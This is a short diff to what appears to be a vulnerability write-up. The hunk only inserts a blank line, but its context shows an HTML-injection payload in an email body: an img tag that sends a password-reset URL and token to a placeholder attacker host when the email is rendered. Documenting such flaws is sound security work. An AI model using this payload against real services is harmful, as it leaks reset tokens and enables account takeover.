@@ -54,6 +54,7 @@ email=victim@example.com&emailBody=<img src="http://attacker.example.com/?id=
 ```
 
 Rendered email:
+
 ```html
 <img src="http://attacker.example.com/?id=https://target.example.com/reset?token=SECRET_TOKEN">
 ```
